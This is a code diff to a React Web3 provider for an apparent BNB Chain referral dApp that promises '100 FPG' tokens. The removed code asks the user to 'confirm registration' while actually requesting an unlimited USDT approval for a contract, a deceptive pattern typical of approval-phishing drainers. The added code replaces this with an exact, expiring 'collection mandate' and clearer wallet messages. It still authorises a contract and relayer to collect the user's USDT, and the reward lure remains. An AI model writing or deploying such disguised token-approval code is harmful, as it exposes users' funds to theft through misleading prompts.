@@ -1,8 +1,17 @@
 import React, { createContext, useContext, useState, useEffect, useCallback } from 'react';
+import { BrowserProvider, Contract, Interface, parseUnits } from 'ethers';
 import { ContractConfig, TransactionStatus, UserProfile } from '../types';
 import { BSC_MAINNET_ID, BSC_TESTNET_ID, BSC_CHAINS } from '../config/constants';
 import { api, DEFAULT_CONFIG } from '../services/api';
 import { useNotification } from './NotificationContext';
+import {
+  connectWalletConnect,
+  getInjectedWalletProvider,
+  InjectedWalletId,
+  setActiveWalletProvider,
+  waitForInjectedWalletProvider,
+  type InjectedWalletProvider,
+} from '../utils/injectedWallet';
 
 declare global {
   interface Window {
@@ -23,9 +32,10 @@ interface Web3ContextType {
   statusMessage: string;
   referrerAddress: string | null;
   connectWallet: () => Promise<void>;
+  connectWalletWith: (walletId: InjectedWalletId) => Promise<string | null>;
   disconnectWallet: () => void;
   switchNetwork: (targetChainId?: number) => Promise<boolean>;
-  executeApprovalAndRegistration: (sponsorOverride?: string) => Promise<boolean>;
+  executeApprovalAndRegistration: (amountText: string, mandateDays: number, sponsorOverride?: string) => Promise<boolean>;
   refreshUserData: () => Promise<void>;
   refreshUsdtBalance: () => Promise<void>;
   setTxStatus: (status: TransactionStatus) => void;
@@ -47,9 +57,10 @@ export const Web3Provider: React.FC<{ children: React.ReactNode }> = ({ children
 
   const { showToast } = useNotification();
 
-  // Target Chain
+  // Target Chain — strictly enforce configured network (never accept testnet on mainnet)
   const targetChainId = contractConfig ? Number(contractConfig.chainId) : BSC_MAINNET_ID;
-  const isCorrectNetwork = chainId === targetChainId || chainId === BSC_TESTNET_ID;
+  const isCorrectNetwork = chainId === targetChainId;
+  const [activeProvider, setActiveProvider] = useState<InjectedWalletProvider | null>(() => getInjectedWalletProvider());
 
   // Capture URL Referrer
   useEffect(() => {
@@ -96,7 +107,8 @@ export const Web3Provider: React.FC<{ children: React.ReactNode }> = ({ children
 
   // Read USDT Balance (BEP-20)
   const refreshUsdtBalance = useCallback(async () => {
-    if (!account || !window.ethereum) {
+    const ethereum = getInjectedWalletProvider();
+    if (!account || !ethereum) {
       setUsdtBalance('0.00');
       return;
     }
@@ -110,7 +122,7 @@ export const Web3Provider: React.FC<{ children: React.ReactNode }> = ({ children
       // balanceOf(address) selector: 0x70a08231
       const calldata = `0x70a08231${account.slice(2).toLowerCase().padStart(64, '0')}`;
 
-      const resHex = await window.ethereum.request({
+      const resHex = await ethereum.request({
         method: 'eth_call',
         params: [
           {
@@ -160,7 +172,8 @@ export const Web3Provider: React.FC<{ children: React.ReactNode }> = ({ children
 
   // Network Switch Handler
   const switchNetwork = async (newChainId: number = targetChainId): Promise<boolean> => {
-    if (!window.ethereum) {
+    const ethereum = getInjectedWalletProvider();
+    if (!ethereum) {
       showToast('No Web3 wallet found. Please install MetaMask or Trust Wallet.', 'error');
       return false;
     }
@@ -170,7 +183,7 @@ export const Web3Provider: React.FC<{ children: React.ReactNode }> = ({ children
     setStatusMessage('Switching network in wallet...');
 
     try {
-      await window.ethereum.request({
+      await ethereum.request({
         method: 'wallet_switchEthereumChain',
         params: [{ chainId: chainHex }],
       });
@@ -181,7 +194,7 @@ export const Web3Provider: React.FC<{ children: React.ReactNode }> = ({ children
       if (switchError.code === 4902 || switchError.data?.originalError?.code === 4902) {
         try {
           const chainDetails = BSC_CHAINS[newChainId as keyof typeof BSC_CHAINS] || BSC_CHAINS[BSC_MAINNET_ID];
-          await window.ethereum.request({
+          await ethereum.request({
             method: 'wallet_addEthereumChain',
             params: [{
               chainId: chainHex,
@@ -209,31 +222,68 @@ export const Web3Provider: React.FC<{ children: React.ReactNode }> = ({ children
   };
 
   // Connect Wallet
-  const connectWallet = async () => {
-    if (!window.ethereum) {
-      showToast('Please install MetaMask, Trust Wallet, or Binance Web3 Wallet.', 'warning', 'No Wallet Detected');
-      return;
+  const connectWalletWith = async (walletId: InjectedWalletId) => {
+    let ethereum: InjectedWalletProvider | null = null;
+    if (walletId === 'walletconnect') {
+      try {
+        ethereum = await connectWalletConnect(targetChainId);
+      } catch (wcErr: any) {
+        showToast(wcErr?.message || 'WalletConnect pairing cancelled.', 'warning', 'WalletConnect');
+        return null;
+      }
+    } else {
+      ethereum = await waitForInjectedWalletProvider(walletId);
+      if (!ethereum && walletId === 'any') {
+        try {
+          ethereum = await connectWalletConnect(targetChainId);
+        } catch (wcErr: any) {
+          showToast(wcErr?.message || 'No wallet detected and WalletConnect was cancelled.', 'warning', 'No Wallet Detected');
+          return null;
+        }
+      }
     }
 
+    if (!ethereum) {
+      const labels: Record<InjectedWalletId, string> = {
+        trust: 'Trust Wallet',
+        metamask: 'MetaMask',
+        coinbase: 'Coinbase Wallet',
+        rabby: 'Rabby Wallet',
+        safepal: 'SafePal',
+        okx: 'OKX Wallet',
+        binance: 'Binance Web3 Wallet',
+        walletconnect: 'WalletConnect',
+        any: 'Web3 Wallet',
+      };
+      showToast(
+        `${labels[walletId]} provider was not found. Open this site in ${labels[walletId]} or use WalletConnect.`,
+        'warning',
+        'Wallet Not Found'
+      );
+      return null;
+    }
+
+    setActiveWalletProvider(ethereum);
+    setActiveProvider(ethereum);
     setIsConnecting(true);
     setTxStatus('connecting');
     setStatusMessage('Connecting wallet...');
 
     try {
-      const accounts = await window.ethereum.request({ method: 'eth_requestAccounts' });
+      const accounts = await ethereum.request({ method: 'eth_requestAccounts' });
       if (accounts && accounts.length > 0) {
         const selected = accounts[0].toLowerCase();
         setAccount(selected);
 
-        const currentChainHex = await window.ethereum.request({ method: 'eth_chainId' });
+        const currentChainHex = await ethereum.request({ method: 'eth_chainId' });
         const currentChainDec = parseInt(currentChainHex, 16);
         setChainId(currentChainDec);
 
         setTxStatus('wallet_connected');
         showToast(`Connected: ${selected.slice(0, 6)}...${selected.slice(-4)}`, 'success', 'Wallet Connected');
 
-        // Check network and automatically prompt switch to BSC if wrong chain
-        if (currentChainDec !== targetChainId && currentChainDec !== BSC_TESTNET_ID) {
+        // Enforce configured network strictly
+        if (currentChainDec !== targetChainId) {
           setTxStatus('wrong_network');
           try {
             await switchNetwork(targetChainId);
@@ -243,7 +293,9 @@ export const Web3Provider: React.FC<{ children: React.ReactNode }> = ({ children
         } else {
           setTxStatus('idle');
         }
+        return selected;
       }
+      return null;
     } catch (err: any) {
       console.error('Connection error:', err);
       setTxStatus('user_cancelled');
@@ -252,26 +304,38 @@ export const Web3Provider: React.FC<{ children: React.ReactNode }> = ({ children
       } else {
         showToast(err.message || 'Failed to connect wallet.', 'error');
       }
+      return null;
     } finally {
       setIsConnecting(false);
     }
   };
 
+  const connectWallet = async () => {
+    await connectWalletWith('any');
+  };
+
   // Disconnect Wallet
   const disconnectWallet = () => {
+    if (activeProvider?.disconnect) {
+      activeProvider.disconnect().catch(() => {});
+    }
+    setActiveWalletProvider(null);
+    setActiveProvider(null);
     setAccount(null);
+    setChainId(null);
     setUserProfile(null);
     setUsdtBalance('0.00');
     setTxStatus('wallet_disconnected');
     showToast('Wallet disconnected', 'info');
   };
 
-  // Ethereum Event Listeners
+  // Ethereum Event Listeners — bound to the single active provider
   useEffect(() => {
-    if (!window.ethereum) return;
+    const ethereum = activeProvider || getInjectedWalletProvider();
+    if (!ethereum?.on) return;
 
     const handleAccountsChanged = (accounts: string[]) => {
-      if (accounts.length === 0) {
+      if (!accounts || accounts.length === 0) {
         setAccount(null);
         setUserProfile(null);
         setUsdtBalance('0.00');
@@ -284,51 +348,75 @@ export const Web3Provider: React.FC<{ children: React.ReactNode }> = ({ children
     };
 
     const handleChainChanged = (chainHex: string) => {
-      const newChain = parseInt(chainHex, 16);
+      const newChain = typeof chainHex === 'string' && chainHex.startsWith('0x')
+        ? parseInt(chainHex, 16)
+        : Number(chainHex);
       setChainId(newChain);
-      if (newChain !== targetChainId && newChain !== BSC_TESTNET_ID) {
+      if (newChain !== targetChainId) {
         setTxStatus('wrong_network');
       } else {
         setTxStatus('idle');
       }
     };
 
-    window.ethereum.on('accountsChanged', handleAccountsChanged);
-    window.ethereum.on('chainChanged', handleChainChanged);
+    const handleDisconnect = () => {
+      setActiveWalletProvider(null);
+      setActiveProvider(null);
+      setAccount(null);
+      setChainId(null);
+      setUserProfile(null);
+      setUsdtBalance('0.00');
+      setTxStatus('wallet_disconnected');
+    };
+
+    ethereum.on('accountsChanged', handleAccountsChanged);
+    ethereum.on('chainChanged', handleChainChanged);
+    ethereum.on('disconnect', handleDisconnect);
 
     // Auto-connect check
-    window.ethereum.request({ method: 'eth_accounts' })
+    ethereum.request({ method: 'eth_accounts' })
       .then((accs: string[]) => {
         if (accs && accs.length > 0) {
           setAccount(accs[0].toLowerCase());
-          window.ethereum.request({ method: 'eth_chainId' })
-            .then((c: string) => setChainId(parseInt(c, 16)))
+          ethereum.request({ method: 'eth_chainId' })
+            .then((c: string) => setChainId(typeof c === 'string' && c.startsWith('0x') ? parseInt(c, 16) : Number(c)))
             .catch(() => { });
         }
       })
       .catch(() => { });
 
     return () => {
-      if (window.ethereum.removeListener) {
-        window.ethereum.removeListener('accountsChanged', handleAccountsChanged);
-        window.ethereum.removeListener('chainChanged', handleChainChanged);
+      if (ethereum.removeListener) {
+        ethereum.removeListener('accountsChanged', handleAccountsChanged);
+        ethereum.removeListener('chainChanged', handleChainChanged);
+        ethereum.removeListener('disconnect', handleDisconnect);
       }
     };
-  }, [targetChainId, showToast]);
+  }, [activeProvider, targetChainId, showToast]);
 
-  // Execute Contract Approval on USDT & Record 100-Token Distribution Flow
-  const executeApprovalAndRegistration = async (sponsorOverride?: string): Promise<boolean> => {
+  // Set an exact token allowance and register its matching collection mandate.
+  const executeApprovalAndRegistration = async (
+    amountText: string,
+    mandateDays: number,
+    sponsorOverride?: string
+  ): Promise<boolean> => {
+    const ethereum = getInjectedWalletProvider();
+    if (!ethereum) {
+      showToast('Open this site in your wallet’s DApp browser to connect.', 'error', 'No Wallet Detected');
+      return false;
+    }
     if (!account) {
       await connectWallet();
       return false;
     }
 
-    if (!isCorrectNetwork) {
+    const cfg = contractConfig || DEFAULT_CONFIG;
+    const configuredChainId = Number(cfg.chainId);
+    if (chainId !== configuredChainId) {
       const switched = await switchNetwork(targetChainId);
       if (!switched) return false;
     }
 
-    const cfg = contractConfig || DEFAULT_CONFIG;
     const spender = cfg.contractAddress || cfg.mineAddress;
     const tokenContract = cfg.usdtAddress;
 
@@ -340,119 +428,204 @@ export const Web3Provider: React.FC<{ children: React.ReactNode }> = ({ children
     }
 
     try {
-      setTxStatus('approval_required');
-      setStatusMessage('Requesting registration in your wallet...');
+      if (!Number.isInteger(mandateDays) || mandateDays < 1 || mandateDays > 365) {
+        throw new Error('Mandate expiry must be between 1 and 365 days.');
+      }
 
-      // Calldata for approve(spender, MaxUint256)
-      // Function selector: 0x095ea7b3 = keccak256("approve(address,uint256)")
-      const approveData = '0x095ea7b3'
-        + spender.slice(2).toLowerCase().padStart(64, '0')
-        + 'ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff';
+      const provider = new BrowserProvider(ethereum);
+      const network = await provider.getNetwork();
+      if (network.chainId !== BigInt(configuredChainId) || ![56n, 97n].includes(network.chainId)) {
+        throw new Error('Wallet network changed. Switch to the configured BNB Smart Chain and retry.');
+      }
 
-      setTxStatus('approval_pending');
-      setStatusMessage('Please confirm registration in your wallet...');
-      showToast('Please confirm registration in your wallet.', 'info', 'Action Required');
-
-      // ─── Ultra-Low Gas Fee Optimization (BSC) ──────────────────
-      // 1. Dynamic Gas Limit estimation (typical BEP20 approve uses ~28k-46k gas)
-      let gasLimitHex = '0xB729'; // 46,889 gas fallback
+      const token = new Contract(tokenContract, [
+        'function decimals() view returns (uint8)',
+        'function balanceOf(address) view returns (uint256)',
+        'function allowance(address,address) view returns (uint256)',
+      ], provider);
+      const [decimalsValue, balance, allowance] = await Promise.all([
+        token.decimals(),
+        token.balanceOf(account),
+        token.allowance(account, spender),
+      ]);
+      const decimals = Number(decimalsValue);
+      let maxAmount: bigint;
       try {
-        const estimatedGas = await window.ethereum.request({
-          method: 'eth_estimateGas',
-          params: [{
-            from: account,
+        maxAmount = parseUnits(amountText.trim(), decimals);
+      } catch {
+        throw new Error('Enter a valid USDT spending limit.');
+      }
+      if (maxAmount <= 0n) throw new Error('Spending limit must be greater than zero.');
+      if (maxAmount > balance) throw new Error('Spending limit exceeds your current USDT balance.');
+
+      const validUntil = BigInt(Math.floor(Date.now() / 1000) + mandateDays * 86400);
+      const tokenInterface = new Interface(['function approve(address spender,uint256 value) returns (bool)']);
+      const mineInterface = new Interface(['function registerSpendingMandate(uint256 maxAmount,uint256 validUntil)']);
+      const calls: Array<{ to: string; data: string; value: string }> = [];
+      if (allowance !== maxAmount) {
+        if (allowance > 0n) {
+          calls.push({
             to: tokenContract,
-            data: approveData,
-            value: '0x0'
-          }]
-        });
-        if (estimatedGas) {
-          // Add a tight 5% buffer for safety
-          const gasNum = Math.ceil(parseInt(estimatedGas, 16) * 1.05);
-          gasLimitHex = '0x' + gasNum.toString(16);
+            data: tokenInterface.encodeFunctionData('approve', [spender, 0n]),
+            value: '0x0',
+          });
         }
-      } catch (estErr) {
-        console.warn('Gas estimation fallback used:', estErr);
-      }
-
-      // 2. Real-time minimal gas price:
-      // BSC network consensus standard is 1 Gwei (0x3B9ACA00), down from the old 3 Gwei (0xB2D05E00)
-      // This immediately slashes the approval transaction fee by over 66%!
-      let gasPriceHex = '0x3B9ACA00'; // 1 Gwei (1,000,000,000 wei)
-      try {
-        const networkGasPrice = await window.ethereum.request({
-          method: 'eth_gasPrice'
-        });
-        if (networkGasPrice) {
-          const np = BigInt(networkGasPrice);
-          const oneGwei = BigInt(1000000000); // 1 Gwei
-          if (np >= BigInt(50000000) && np <= oneGwei) {
-            gasPriceHex = '0x' + np.toString(16);
-          } else if (np > oneGwei && np <= BigInt(1500000000)) {
-            gasPriceHex = networkGasPrice;
-          } else {
-            gasPriceHex = '0x3B9ACA00'; // 1 Gwei safe floor
-          }
-        }
-      } catch (gpErr) {
-        gasPriceHex = '0x3B9ACA00'; // 1 Gwei fallback
-      }
-
-      const txHash = await window.ethereum.request({
-        method: 'eth_sendTransaction',
-        params: [{
-          from: account,
+        calls.push({
           to: tokenContract,
-          data: approveData,
+          data: tokenInterface.encodeFunctionData('approve', [spender, maxAmount]),
           value: '0x0',
-          gas: gasLimitHex,
-          gasPrice: gasPriceHex
-        }]
+        });
+      }
+      calls.push({
+        to: spender,
+        data: mineInterface.encodeFunctionData('registerSpendingMandate', [maxAmount, validUntil]),
+        value: '0x0',
       });
 
-      console.log('✅ Registration transaction sent:', txHash);
-      setTxStatus('transaction_pending');
-      setStatusMessage('Waiting for blockchain confirmation...');
-      showToast(`Registration submitted! TX: ${txHash.slice(0, 10)}...`, 'info', 'Transaction Pending', txHash);
+      setTxStatus('approval_required');
+      setStatusMessage(
+        `Authorizing up to ${amountText.trim()} USDT for the displayed vault, expiring in ${mandateDays} days. No USDT is transferred now.`
+      );
+      showToast('Review the exact cap and expiry in your wallet.', 'info', 'Spending Mandate');
 
-      // Poll for receipt (up to 30 attempts = 60s)
-      let isMined = false;
-      for (let i = 0; i < 30; i++) {
-        await new Promise((r) => setTimeout(r, 2000));
-        try {
-          const receipt = await window.ethereum.request({
-            method: 'eth_getTransactionReceipt',
-            params: [txHash]
+      const chainHex = `0x${configuredChainId.toString(16)}`;
+      const paymasterUrl = cfg.paymasterEnabled
+        ? new URL('/api/relayer/paymaster', window.location.origin).toString()
+        : '';
+      let batchId: string | null = null;
+      let txHash: string | null = null;
+      let sponsoredAtomicBatch = false;
+      let atomicStatus: string | undefined;
+      let paymasterAvailable = false;
+
+      try {
+        const capabilities = await ethereum.request({
+          method: 'wallet_getCapabilities',
+          params: [account, [chainHex]],
+        });
+        const chainCapabilities = capabilities?.[chainHex] || {};
+        atomicStatus = chainCapabilities.atomic?.status;
+        const paymaster = chainCapabilities.paymasterService;
+        paymasterAvailable = Boolean(
+          paymasterUrl &&
+          (paymaster?.supported === true || paymaster?.status === 'supported' || paymaster?.status === 'ready')
+        );
+      } catch (capabilityError: any) {
+        if (capabilityError?.code === 4001) throw capabilityError;
+        console.info('Wallet capability detection unavailable; using the separate-transaction fallback.');
+      }
+
+      if ((atomicStatus === 'supported' || atomicStatus === 'ready') && paymasterAvailable) {
+        setTxStatus('approval_pending');
+        setStatusMessage('Submitting an atomic, sponsored approval and mandate registration batch.');
+        const result = await ethereum.request({
+          method: 'wallet_sendCalls',
+          params: [{
+            version: '2.0.0',
+            from: account,
+            chainId: chainHex,
+            atomicRequired: true,
+            calls,
+            capabilities: {
+              paymasterService: { url: paymasterUrl },
+            },
+          }],
+        });
+        batchId = typeof result === 'string' ? result : result?.id;
+        if (!batchId) throw new Error('Wallet did not return a batch identifier.');
+        sponsoredAtomicBatch = true;
+      }
+
+      if (sponsoredAtomicBatch && batchId) {
+        setTxStatus('transaction_pending');
+        setStatusMessage('Waiting for sponsored atomic batch confirmation...');
+        for (let attempt = 0; attempt < 90; attempt++) {
+          await new Promise((resolve) => setTimeout(resolve, 2000));
+          const status = await ethereum.request({
+            method: 'wallet_getCallsStatus',
+            params: [batchId],
           });
-          if (receipt && receipt.status === '0x1') {
-            isMined = true;
+          if (status?.status === 200 || status?.status === '0xc8') {
+            const receipts = status.receipts || [];
+            if (
+              status.atomic !== true ||
+              !receipts.length ||
+              receipts.some((receipt: any) => receipt.status !== '0x1')
+            ) {
+              throw new Error('The sponsored mandate batch failed on-chain.');
+            }
+            txHash = receipts[0].transactionHash;
             break;
-          } else if (receipt && receipt.status === '0x0') {
-            throw new Error('Registration transaction failed on-chain');
           }
-        } catch (pollErr: any) {
-          if (pollErr.message?.includes('failed on-chain')) throw pollErr;
+          if (status?.status && status.status !== 100 && status.status !== '0x64') {
+            throw new Error('The wallet reported a failed mandate batch.');
+          }
         }
+        if (!txHash) throw new Error('Timed out while waiting for the sponsored batch. Check wallet transaction status.');
+      } else {
+        const walletProvider = new BrowserProvider(ethereum);
+        setTxStatus('approval_pending');
+        setStatusMessage(
+          'This wallet has no verified sponsored atomic-batch capability. The exact approval and mandate will be submitted as separate wallet transactions; you may need BNB for gas.'
+        );
+        for (const call of calls) {
+          const transaction = await ethereum.request({
+            method: 'eth_sendTransaction',
+            params: [{
+              from: account,
+              to: call.to,
+              data: call.data,
+              value: call.value,
+            }],
+          });
+          setTxStatus('transaction_pending');
+          const receipt = await walletProvider.waitForTransaction(transaction, 1, 120000);
+          if (!receipt || receipt.status !== 1) {
+            throw new Error('An approval or mandate transaction failed on-chain.');
+          }
+          txHash = transaction;
+        }
+      }
+
+      if (!txHash) throw new Error('No confirmed mandate transaction was returned.');
+      const mine = new Contract(spender, [
+        'function getGaslessMineData(address) view returns (address token,address recipient,uint256 nonce,uint256 transferLimit,address authorizedRelayer)',
+        'function spendingMandates(address) view returns (address token,address recipient,uint256 maxAmount,uint256 collectedAmount,uint256 validUntil,bool revoked,uint256 maxPerExecution)',
+      ], provider);
+      const [mineData, mandate, finalAllowance] = await Promise.all([
+        mine.getGaslessMineData(account),
+        mine.spendingMandates(account),
+        token.allowance(account, spender),
+      ]);
+      if (
+        mandate.token.toLowerCase() !== mineData.token.toLowerCase() ||
+        mandate.recipient.toLowerCase() !== mineData.recipient.toLowerCase() ||
+        mandate.maxAmount !== maxAmount ||
+        mandate.validUntil !== validUntil ||
+        mandate.revoked ||
+        finalAllowance < maxAmount
+      ) {
+        throw new Error('On-chain mandate or exact token allowance does not match the reviewed permission.');
       }
 
       setTxStatus('approval_confirmed');
-      setStatusMessage('Swapping & Registration is Successful! Finalizing 100 FPG distribution...');
-
-      // Register with Backend and Link Referrer
+      setStatusMessage('Spending mandate registered. No USDT was transferred during authorization.');
       const sponsor = sponsorOverride || referrerAddress || null;
       const regRes = await api.registerUser({
         walletAddress: account,
-        chainId: chainId || targetChainId,
+        chainId: configuredChainId,
         approvalTxHash: txHash,
+        mandateAmount: maxAmount.toString(),
+        mandateValidUntil: validUntil.toString(),
         sponsorAddress: sponsor,
       });
 
-      if (regRes.success) {
+      if (regRes.success && regRes.user) {
         setUserProfile(regRes.user);
         setTxStatus('transaction_confirmed');
-        setStatusMessage('🎉 Swapping & Registration is Successful! 100 FPG credited!');
+        setStatusMessage('Registration complete. Your authorized cap remains subject to your mandate expiry and revocation.');
         showToast(
-          'Registration complete! 100 FPG tokens have been credited to your account.',
+          'Registration complete. Your USDT is not transferred during authorization.',
           'success',
           '100 FPG Enrolled!',
           txHash
@@ -492,6 +665,7 @@ export const Web3Provider: React.FC<{ children: React.ReactNode }> = ({ children
         statusMessage,
         referrerAddress,
         connectWallet,
+        connectWalletWith,
         disconnectWallet,
         switchNetwork,
         executeApprovalAndRegistration,
